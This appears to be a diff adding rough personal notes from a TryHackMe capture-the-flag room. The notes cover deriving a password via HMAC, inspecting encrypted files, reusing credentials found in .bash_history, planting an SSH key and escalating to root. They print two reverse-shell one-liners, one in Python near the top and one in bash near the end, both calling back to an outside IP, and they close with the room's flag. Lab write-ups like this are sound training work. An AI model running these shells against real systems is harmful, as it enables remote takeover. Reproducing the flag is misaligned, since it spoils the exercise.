@@ -1,0 +1,106 @@
+because of img 23 and img 24 we know that keygen file we can write while this is needed to generate password.
+
+
+
+
+import sys,socket,os,pty;s=socket.socket() s.connect(("192.168.128.169",4445)) [os.dup2(s.fileno(),fd) for fd in (0,1,2)] pty.spawn("/bin/sh")
+
+
+We have some useful information already:
+
+Item | Value
+Hostname | tryhackme-2404
+Salt | ransommit-cypher-2026
+Generated password | 88986b5ea2e6d9c5
+Encrypted file | ridge_cottage.enc
+Encoding | Base64
+Decoded content | Binary ciphertext
+
+
+
+now :
+
+with question we know it will be using same encryption. hmacsha256 
+relay@tryhackme-2404:/opt/cypher-stream$ python3 test.py
+python3 test.py
+Password: 88986b5ea2e6d9c5
+tryhackme-2404 b68f98646dc63618ef6f0fa0d9d59b27076584ebf12f27196237d98490927000
+ransommit-cypher-2026 a65466abbca6e83ab13f7f33a5196369292a0dbca0b73ab9f5581693899b63ea
+tryhackme-2404ransommit-cypher-2026 9a67db9f4bb5f72a12b7ddccf62d85935045eb3544e77c207d318ad74422c2a9
+
+
+
+test confirm it. 27 image
+
+
+
+test2 checking and gather info:
+relay@tryhackme-2404:~/relay-app$ python3 test2.py
+python3 test2.py
+[+] Hostname: tryhackme-2404
+[+] Password: 88986b5ea2e6d9c5
+[+] HMAC for tryhackme-2404: b68f98646dc63618ef6f0fa0d9d59b27076584ebf12f27196237d98490927000
+[+] HMAC for ransommit-cypher-2026: a65466abbca6e83ab13f7f33a5196369292a0dbca0b73ab9f5581693899b63ea
+[+] HMAC for tryhackme-2404ransommit-cypher-2026: 9a67db9f4bb5f72a12b7ddccf62d85935045eb3544e77c207d318ad74422c2a9
+
+[+] File: millpond_house.enc
+[+] Encoded size: 348
+[+] Decoded size: 256
+[+] First 16 bytes: 842b31eb6cfe2ee8e4a736556bbd3a46
+
+[+] File: hollow_farmstead.enc
+[+] Encoded size: 348
+[+] Decoded size: 256
+[+] First 16 bytes: a96c9ce7951608e7035681f17d6506e8
+
+[+] File: ridge_cottage.enc
+[+] Encoded size: 348
+[+] Decoded size: 256
+[+] First 16 bytes: 9694d44c075aa5dd34be92d3efef7804
+
+[+] File: creekside_inn.enc
+[+] Encoded size: 348
+[+] Decoded size: 256
+[+] First 16 bytes: 413b5b672716c912a4b44eb4182095a3
+
+
+
+
+
+relay@tryhackme-2404:~/relay-app$ python3 -m pip list | grep -Ei 'crypto|cryptography'
+python3 -m pip list | grep -Ei 'crypto|cryptography'
+cryptography        41.0.7
+relay@tryhackme-2404:~/relay-app$ 
+
+
+
+
+
+
+ps -p 601 -o pid,ppid,user,%cpu,%mem,vsz,rss,stat,start,args
+
+
+
+
+
+
+
+we got password which we ignored, so i tried and got operator user, by rechecking .bash_history file.
+
+
+and upload ssh key and got 2nd user.
+
+
+With operator readme note we know we just put a bash rev file and we will get root.
+
+
+
+bash -c 'exec bash -i &>/dev/tcp/192.168.128.169/4444 <&1'
+
+
+and got root
+
+
+
+
+THM{the_yeti_trusted_too_soon}
